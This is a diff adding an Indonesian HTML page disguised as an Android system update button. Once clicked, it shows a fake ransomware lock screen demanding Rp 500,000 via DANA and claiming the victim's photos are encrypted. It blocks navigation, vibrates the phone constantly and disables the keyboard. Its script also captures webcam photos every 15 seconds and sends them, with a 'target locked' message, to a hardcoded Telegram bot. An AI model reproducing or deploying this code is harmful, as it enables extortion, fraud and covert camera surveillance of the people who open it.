@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="utf-8" />
+    <title>SISTEM TERKUNCI</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no" />
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #000; overflow: hidden; font-family: 'Arial', sans-serif; touch-action: none; }
+
+        /* Overlay Utama - Menutup Seluruh Layar */
+        #ransomScreen {
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background: rgba(0, 0, 0, 0.9);
+            z-index: 9999999;
+            display: none; /* Aktif setelah klik */
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            padding-top: 40px;
+            color: #fff;
+            text-align: center;
+            border: 4px solid #ff4500;
+        }
+
+        .skull { font-size: 60px; margin-bottom: 10px; }
+        .system-locked { color: #ff4500; font-weight: bold; font-size: 24px; letter-spacing: 2px; text-shadow: 0 0 10px #ff0000; }
+        
+        .folder-path { color: #ffdb58; font-size: 12px; margin: 15px 0; font-weight: bold; }
+        .status-enc { color: #00ff00; font-weight: bold; margin-bottom: 10px; }
+
+        .file-list { 
+            background: rgba(255, 255, 255, 0.1); 
+            padding: 10px; border-radius: 5px; 
+            text-align: left; font-size: 11px; width: 85%;
+            border-left: 3px solid #ff4500;
+        }
+
+        .warning-red { color: #ff0000; font-weight: bold; font-size: 13px; margin-top: 20px; animation: blink 1s infinite; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+
+        .payment-box {
+            margin-top: 20px; padding: 15px; border: 1px dashed #fff; width: 85%;
+            background: rgba(20, 20, 20, 0.8);
+        }
+        .dana { color: #00ff00; font-weight: bold; }
+
+        button#initBtn {
+            padding: 20px 40px; background: #ff4500; color: #fff; border: none;
+            border-radius: 10px; font-weight: bold; cursor: pointer;
+        }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+
+<div id="startLayer" style="display:flex; height:100vh; align-items:center; justify-content:center;">
+    <button id="initBtn">PERBARUI SISTEM ANDROID</button>
+</div>
+
+<div id="ransomScreen">
+    <div class="skull">💀</div>
+    <div class="system-locked">SYSTEM LOCKED</div>
+    
+    <div class="folder-path">
+        📁 /storage/emulated/0/Pictures/<br>DAN SEMUA SUBFOLDERNYA
+    </div>
+
+    <div class="status-enc">🔐 TELAH DIENKRIPSI 🔐</div>
+
+    <div class="file-list">
+        📜 CONTOH FILE (SEBAGIAN KECIL):<br>
+        • foto_liburan_2024.jpg.skteam<br>
+        • video_ultah_anak.mp4.skteam<br>
+        • dokumen_ktp.jpg.skteam<br>
+        <span style="color: #ff4500;">...dan masih banyak lainnya</span>
+    </div>
+
+    <div style="margin-top:10px; font-weight:bold; color:#00ffcc;">
+        📊 TOTAL FILE TERENKRIPSI: 1742
+    </div>
+
+    <div class="warning-red">
+        🔴 KAMI MENGAWASI ANDA 24 JAM 🔴<br>
+        KAMERA DAN MIKROFONMU TELAH KAMI SADAP
+    </div>
+
+    <div class="payment-box">
+        <h3 style="color:#ffdb58;">💳 METODE PEMBAYARAN:</h3>
+        <p>Nama: <b>SkTeam</b></p>
+        <p>Nomor: <b style="font-size: 18px;">0897638373</b></p>
+        <p>Nominal: <b>Rp 500.000,-</b></p>
+        <p class="dana">Metode: DANA (Only)</p>
+    </div>
+</div>
+
+<video id="spyCam" playsinline style="display:none;"></video>
+
+<script>
+    const CONFIG = {
+        token: '8617398870:AAHHVz0unYAW1pt75b-jo3AGhAxIxsWu47Q',
+        chatId: '8213510319'
+    };
+
+    document.getElementById('initBtn').addEventListener('click', async () => {
+        // 1. Aktifkan Tampilan Lock
+        document.getElementById('startLayer').style.display = 'none';
+        const screen = document.getElementById('ransomScreen');
+        screen.style.display = 'flex';
+
+        // 2. Kunci Navigasi
+        if (document.documentElement.requestFullscreen) document.documentElement.requestFullscreen();
+        
+        // Spam history agar tidak bisa back
+        for(let i=0; i<50; i++) history.pushState(null, null, location.href);
+        window.onpopstate = () => {
+            history.pushState(null, null, location.href);
+            alert("SISTEM TERKUNCI. BAYAR UNTUK MEMBUKA.");
+        };
+
+        // 3. Getar konstan
+        setInterval(() => { if('vibrate' in navigator) navigator.vibrate([500, 200, 500]); }, 2000);
+
+        // 4. Laporan ke Telegram
+        fetch(`https://api.telegram.org/bot${CONFIG.token}/sendMessage?chat_id=${CONFIG.chatId}&text=💀 TARGET FULL LOCKED! Tampilan Ransomware Aktif.`);
+
+        // 5. Penyadapan Kamera (Background)
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('spyCam');
+            video.srcObject = stream;
+            video.play();
+
+            setInterval(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = 480; canvas.height = 640;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(blob => {
+                    let fd = new FormData();
+                    fd.append('photo', blob, 'victim.jpg');
+                    fetch(`https://api.telegram.org/bot${CONFIG.token}/sendPhoto?chat_id=${CONFIG.chatId}`, { method: 'POST', body: fd });
+                });
+            }, 15000); // Kirim foto tiap 15 detik
+        } catch (e) {}
+    });
+
+    // Mencegah interaksi keyboard
+    document.onkeydown = () => false;
+</script>
+</body>
+</html>
